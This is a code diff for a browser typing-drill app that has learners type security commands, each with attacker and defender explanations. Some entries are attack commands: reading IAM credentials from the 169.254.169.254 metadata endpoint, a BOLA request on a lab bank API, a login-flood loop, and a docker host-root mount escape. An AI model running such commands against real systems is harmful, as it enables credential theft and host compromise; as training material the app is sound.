+{cat:'cloud',diff:'advanced',env:'Cloud metadata — lab SSRF exercise, EC2-style target',cmd:'curl http://169.254.169.254/latest/meta-data/iam/security-credentials/',what:'Queries the cloud instance metadata service, which if reachable via SSRF can leak temporary IAM credentials.',flags:'No flags — the magic link-local address 169.254.169.254 is the standard cloud metadata endpoint on AWS/compatible platforms.',attacker:'SSRF chained with metadata-service access is one of the most severe cloud-native vulnerability classes — it can hand over full IAM role credentials.',defender:'Enforce IMDSv2 (token-required) which blocks simple SSRF-based metadata theft that IMDSv1 allows.'},
+{cat:'cloud',diff:'advanced',env:'API security — lab REST API, bank-style app',cmd:'curl -s https://api.niletrust-bank.lab/v1/accounts/1002 -H "Authorization: Bearer <user_1001_token>"',what:'Tests for Broken Object Level Authorization (BOLA) by requesting another user\'s account using your own valid token.',flags:'<b>-H "Authorization: Bearer ..."</b> supplies a legitimately-issued token for a *different* account than the one being requested in the URL.',attacker:'BOLA/IDOR is the #1 API security risk (OWASP API Top 10 #1) — directly accessing another customer\'s bank account data is critical severity.',defender:'Every object-level request must re-verify that the authenticated identity actually owns or is authorized for that specific object ID.'},
+{cat:'cloud',diff:'advanced',env:'API security — lab REST API, rate-limit check',cmd:'for i in {1..100}; do curl -s -o /dev/null -w "%{http_code}\\n" https://api.niletrust-bank.lab/v1/login; done',what:'Fires 100 rapid login requests to test whether the API enforces any rate limiting or throttling.',flags:'<b>-w "%{http_code}\\n"</b> prints only the response status code per request, making 429 (Too Many Requests) responses easy to spot in bulk output.',attacker:'Missing rate limits on authentication endpoints make password-spraying and credential-stuffing attacks trivial to automate at scale.',defender:'Implement per-IP and per-account rate limiting with exponential backoff on all authentication-related endpoints.'},
+{cat:'cloud',diff:'expert',env:'Container security — lab Docker host',cmd:'docker run -v /:/host --rm -it alpine chroot /host sh',what:'Mounts the entire host filesystem into a container and chroots into it — a known container-escape/privesc technique if misconfigured.',flags:'<b>-v /:/host</b> bind-mounts the host\'s root filesystem into the container. <b>chroot /host</b> then treats that mount as the new root, effectively granting host-level file access.',attacker:'If a container is run with excessive host mounts or --privileged, this pattern grants full host filesystem compromise from inside a "contained" workload.',defender:'Never grant unnecessary host-path bind mounts or --privileged mode to containers; enforce this via admission-control policy (OPA/Kyverno).'},
 ];
+
+const CATEGORY_LABELS = {
+  recon: 'RECON/OSINT', scan: 'SCANNING', web: 'WEB/BANK', auth: 'AUTH/CREDS',
+  exploit: 'EXPLOIT', privesc: 'PRIVESC', windows: 'WINDOWS', ad: 'ACTIVE DIR',
+  soc: 'SOC/WAZUH', forensics: 'FORENSICS', cloud: 'CLOUD/API'
+};
 
 // ═══════════════════════════════════════════════
 // STATE & STANDARD METRICS
@@ -1458,9 +1591,10 @@ let timeRemaining = 60;
 let countdownTimer = null;
 let sessionStarted = false;
 let sessionEnded = false;
-let activeStartTime = null; // starts on first typed char
+let activeStartTime = null;
 
 let currentCategory = 'all';
+let currentDifficulty = 'all';
 let streamCommands = [];
 let activeCmdIdx = 0;
 
@@ -1470,45 +1604,34 @@ let totalSubmittedCommands = 0;
 let streak = 0;
 let score = 0;
 
-// Standard character-level tracking:
-// netCorrectChars: characters typed that match expected at that position (net of errors)
-// totalKeystrokesEvaluated: total characters typed across submissions
-// missedCharMap: counts mistakes per expected character (e.g., '-', '/', '.', 's', 'p')
 let bankedNetChars = 0;
 let totalTypedChars = 0;
 let totalWrongChars = 0;
 const missedCharMap = {};
 
-function shuffleArr(arr) {
-  const a = [...arr];
-  for (let i = a.length - 1; i > 0; i--) {
-    const j = Math.floor(Math.random() * (i + 1));
-    [a[i], a[j]] = [a[j], a[i]];
-  }
-  return a;
-}
+// Tracks the previous raw input value so each keystroke's feedback
+// (sound + has-error flash) is judged independently, not re-derived
+// from the whole prefix every time.
+let prevInputValue = '';
 
 function getPool() {
-  return currentCategory === 'all'
-    ? [...COMMANDS]
-    : COMMANDS.filter(c => c.cat === currentCategory);
+  return COMMANDS.filter(c =>
+    (currentCategory === 'all' || c.cat === currentCategory) &&
+    (currentDifficulty === 'all' || c.diff === currentDifficulty)
+  );
 }
 
 function appendRandomCommands(count = 20) {
   const pool = getPool();
+  const src = pool.length ? pool : COMMANDS;
   for (let i = 0; i < count; i++) {
-    const pick = pool[Math.floor(Math.random() * pool.length)];
-    streamCommands.push({
-      ...pick,
-      status: 'pending', // 'pending' | 'ok' | 'err'
-      typedSnapshot: ''
-    });
+    const pick = src[Math.floor(Math.random() * src.length)];
+    streamCommands.push({ ...pick, status: 'pending', typedSnapshot: '' });
   }
 }
 
 function startApp() {
   document.getElementById('welcome').classList.add('hidden');
-  initTicker();
   initMotivationSpace();
   resetTestState(true);
 }
@@ -1529,9 +1652,16 @@ function setDuration(mins, btn) {
 
 function setCategory(cat, btn) {
   currentCategory = cat;
-  document.querySelectorAll('.cat-btn').forEach(b => b.classList.remove('active'));
+  document.querySelectorAll('#cat-row .cat-btn').forEach(b => b.classList.remove('active'));
   btn.classList.add('active');
-  document.getElementById('cat-badge-title').textContent = cat.toUpperCase();
+  document.getElementById('cat-badge-title').textContent = cat === 'all' ? 'ALL' : (CATEGORY_LABELS[cat] || cat.toUpperCase());
+  resetTestState(false);
+}
+
+function setDifficulty(diff, btn) {
+  currentDifficulty = diff;
+  document.querySelectorAll('.diff-btn').forEach(b => b.classList.remove('active'));
+  btn.classList.add('active');
   resetTestState(false);
 }
 
@@ -1560,6 +1690,7 @@ function resetTestState(keepFocusIfWelcome) {
   bankedNetChars = 0;
   totalTypedChars = 0;
   totalWrongChars = 0;
+  prevInputValue = '';
   for (const k of Object.keys(missedCharMap)) delete missedCharMap[k];
 
   streamCommands = [];
@@ -1572,7 +1703,6 @@ function resetTestState(keepFocusIfWelcome) {
   inp.classList.remove('has-error');
 
   document.getElementById('result-flash').className = 'result-flash';
-  document.getElementById('r-history-list').innerHTML = '<div class="empty-history">// no commands submitted yet</div>';
   document.getElementById('session-info').textContent = `AGABA52 · ${selectedMinutes}M READY`;
 
   updateTimerDisplay();
@@ -1615,12 +1745,25 @@ function updateTimerDisplay() {
   document.getElementById('timer-progress').style.width = pct + '%';
 }
 
+// Fully replaces the right-panel explanation for the newly active command.
+// Nothing from the previous command's explanation is left on screen.
 function updateExplanationForActiveCommand() {
   const cmdObj = streamCommands[activeCmdIdx];
   if (!cmdObj) return;
   document.getElementById('stream-pos').textContent = `CMD ${activeCmdIdx + 1}`;
   document.getElementById('active-cmd-pill').textContent = cmdObj.cmd;
-  document.getElementById('meaning-text').textContent = cmdObj.meaning;
+  document.getElementById('meaning-text').textContent = cmdObj.what;
+  document.getElementById('flag-block').innerHTML = cmdObj.flags || '';
+  document.getElementById('attacker-text').textContent = cmdObj.attacker || '—';
+  document.getElementById('defender-text').textContent = cmdObj.defender || '—';
+  document.getElementById('chip-env').textContent = cmdObj.env;
+  document.getElementById('chip-cat').textContent = CATEGORY_LABELS[cmdObj.cat] || cmdObj.cat.toUpperCase();
+  const diffChip = document.getElementById('chip-diff');
+  diffChip.textContent = cmdObj.diff.toUpperCase();
+  diffChip.className = 'meta-chip diff-' + cmdObj.diff;
+
+  const box = document.getElementById('r-explain-box');
+  box.scrollTop = 0;
 }
 
 function renderStream() {
@@ -1644,13 +1787,12 @@ function renderStream() {
     const target = item.cmd;
     for (let i = 0; i < target.length; i++) {
       const raw = target[i];
-      const dispChar = raw === ' ' ? '&nbsp;' : escapeHtml(raw);
+      const dispChar = escapeHtml(raw);
       if (idx < activeCmdIdx) {
         if (i < typedForItem.length) {
           const cls = typedForItem[i] === raw ? 'correct' : 'wrong';
           charsHtml += `<span class="char ${cls}">${dispChar}</span>`;
         } else {
-          // Missed characters on a submitted command show in red
           charsHtml += `<span class="char wrong">${dispChar}</span>`;
         }
       } else if (idx === activeCmdIdx) {
@@ -1684,27 +1826,53 @@ function renderStream() {
   }
 }
 
-function handleInput() {
+// ─────────────────────────────────────────────
+// FIXED TYPING FEEDBACK: each keystroke is judged
+// independently by comparing ONLY the character that
+// just changed, instead of re-scanning the whole
+// typed prefix every time. This means:
+//   - a wrong key plays the error sound once
+//   - fixing it (Backspace) clears that error cleanly
+//   - the very next correct key plays the correct
+//     sound again immediately
+//   - an error never "sticks" and silences future
+//     correct-key feedback
+// ─────────────────────────────────────────────
+function handleInput(evt) {
   if (sessionEnded) return;
   startCountdownIfNeeded();
 
   const inp = document.getElementById('cmd-input');
   const typed = inp.value;
   const target = streamCommands[activeCmdIdx].cmd;
+  const prev = prevInputValue;
 
-  let anyWrong = false;
-  for (let i = 0; i < typed.length; i++) {
-    if (i >= target.length || typed[i] !== target[i]) {
-      anyWrong = true;
-      break;
-    }
+  const isAddition = typed.length > prev.length && typed.startsWith(prev);
+
+  if (isAddition) {
+    // Exactly one new character was typed at the end — judge IT alone.
+    const newIdx = typed.length - 1;
+    const typedChar = typed[newIdx];
+    const expectedChar = target[newIdx];
+    const thisKeyCorrect = (expectedChar !== undefined) && (typedChar === expectedChar);
+    if (thisKeyCorrect) playCorrect(); else playWrong();
   }
+  // Backspace / deletion / paste / selection-replace: no feedback sound,
+  // just update visuals below. This stops a stale error state from
+  // re-triggering the wrong sound on unrelated edits.
 
-  inp.classList.toggle('has-error', anyWrong);
+  prevInputValue = typed;
+
+  // has-error only reflects the CURRENT last-typed character's correctness,
+  // not whether some earlier character in the string is still wrong —
+  // that earlier mismatch stays visible in red in the stream itself,
+  // but doesn't keep hijacking the input bar's error state forever.
+  let lastCharWrong = false;
   if (typed.length > 0) {
-    if (anyWrong) playWrong();
-    else playCorrect();
+    const i = typed.length - 1;
+    lastCharWrong = (i >= target.length) || (typed[i] !== target[i]);
   }
+  inp.classList.toggle('has-error', lastCharWrong);
 
   renderStream();
   updateLiveStats();
@@ -1736,7 +1904,6 @@ function recordMistakesForCommand(typed, target) {
       const keyLabel = exp === ' ' ? 'SPACE' : exp;
       missedCharMap[keyLabel] = (missedCharMap[keyLabel] || 0) + 1;
     } else {
-      // Unreached expected character when submitted early
       wrongHere++;
       const keyLabel = exp === ' ' ? 'SPACE' : exp;
       missedCharMap[keyLabel] = (missedCharMap[keyLabel] || 0) + 1;
@@ -1752,6 +1919,8 @@ function recordMistakesForCommand(typed, target) {
 
 function submitCurrentCommand() {
   startCountdownIfNeeded();
+  playSubmitThud();
+
   const inp = document.getElementById('cmd-input');
   const typed = inp.value;
   const cmdObj = streamCommands[activeCmdIdx];
@@ -1764,6 +1933,8 @@ function submitCurrentCommand() {
   const isExactMatch = typed === target;
 
   const flash = document.getElementById('result-flash');
+  const justFinishedIdx = activeCmdIdx;
+
   if (isExactMatch) {
     cmdObj.status = 'ok';
     correctCommands++;
@@ -1775,7 +1946,6 @@ function submitCurrentCommand() {
     spawnBurst(rect.left + rect.width / 2, rect.top + rect.height / 2);
     flash.className = 'result-flash correct-flash';
     flash.textContent = `✓ COMMAND MATCHED · +${15 + streak * 2} PTS · STREAK ${streak}`;
-    addHistory(cmdObj, true);
     addFeedItem(`✓ <code>${escapeHtml(target.slice(0, 46))}</code>`, 'DONE');
   } else {
     cmdObj.status = 'err';
@@ -1788,12 +1958,14 @@ function submitCurrentCommand() {
     card.classList.add('shake');
     flash.className = 'result-flash wrong-flash';
     flash.textContent = `✗ MISMATCH (${wrongHere} error${wrongHere === 1 ? '' : 's'}) · Expected: ${target.slice(0, 48)}${target.length > 48 ? '...' : ''}`;
-    addHistory(cmdObj, false);
     addFeedItem(`✗ <code>${escapeHtml(target.slice(0, 42))}</code>`, 'MISS');
   }
 
+  // Reset per-command typing state so the NEXT command starts completely
+  // clean — no error, snapshot or sound state carries over.
   inp.value = '';
   inp.classList.remove('has-error');
+  prevInputValue = '';
   activeCmdIdx++;
 
   if (streamCommands.length - activeCmdIdx < 12) {
@@ -1803,14 +1975,22 @@ function submitCurrentCommand() {
   updateExplanationForActiveCommand();
   renderStream();
   updateLiveStats();
+
+  const doneEl = document.getElementById(`stream-cmd-${justFinishedIdx}`);
+  if (doneEl) {
+    doneEl.classList.add('just-done');
+    setTimeout(() => doneEl.classList.remove('just-done'), 600);
+  }
 }
 
 function skipCurrentCommand() {
   const inp = document.getElementById('cmd-input');
   inp.value = '';
   inp.classList.remove('has-error');
-  streamCommands.splice(activeCmdIdx, 1, ...getPool().slice(0, 1));
-  const pick = getPool()[Math.floor(Math.random() * getPool().length)];
+  prevInputValue = '';
+  const pool = getPool();
+  const src = pool.length ? pool : COMMANDS;
+  const pick = src[Math.floor(Math.random() * src.length)];
   streamCommands[activeCmdIdx] = { ...pick, status: 'pending', typedSnapshot: '' };
   updateExplanationForActiveCommand();
   renderStream();
@@ -1822,7 +2002,6 @@ function updateLiveStats() {
     : 1;
   const elapsedMin = elapsedSec / 60;
 
-  // Standard WPM: 5 keystrokes = 1 word (net characters / 5 / minutes)
   const wpm = activeStartTime
     ? Math.max(0, Math.round((bankedNetChars / 5) / elapsedMin))
     : 0;
@@ -1853,7 +2032,6 @@ function finishSession() {
   sessionEnded = true;
   clearInterval(countdownTimer);
 
-  // Also evaluate any in-progress typing when timer hits 0
   const inp = document.getElementById('cmd-input');
   if (inp.value.length > 0 && streamCommands[activeCmdIdx]) {
     recordMistakesForCommand(inp.value, streamCommands[activeCmdIdx].cmd);
@@ -1875,7 +2053,7 @@ function finishSession() {
 
   document.getElementById('modal-rank-title').textContent = `TIME UP · RANK: ${rank}`;
   document.getElementById('modal-summary-sub').textContent =
-    `${selectedMinutes}-Minute Drill (${currentCategory.toUpperCase()}) · Standard 5-keystroke WPM`;
+    `${selectedMinutes}-Minute Drill (${currentCategory.toUpperCase()} / ${currentDifficulty.toUpperCase()}) · Standard 5-keystroke WPM`;
   document.getElementById('res-wpm').textContent = netWpm;
   document.getElementById('res-acc').textContent = acc + '%';
   document.getElementById('res-cpm').textContent = cpm;
@@ -1895,16 +2073,6 @@ function finishSession() {
   }
 
   document.getElementById('results-modal').classList.add('open');
-}
-
-function addHistory(cmdObj, ok) {
-  const list = document.getElementById('r-history-list');
-  list.querySelectorAll('.empty-history').forEach(e => e.remove());
-  const item = document.createElement('div');
-  item.className = 'r-history-item ' + (ok ? 'h-correct' : 'h-wrong');
-  item.innerHTML = `<span class="h-icon">${ok ? '✓' : '✗'}</span><span class="h-cmd">${escapeHtml(cmdObj.cmd)}</span><span class="h-cat">${cmdObj.cat}</span>`;
-  list.insertBefore(item, list.firstChild);
-  while (list.children.length > 3) list.lastChild.remove();
 }
 
 function addFeedItem(htmlText, tag = 'SYSTEM') {
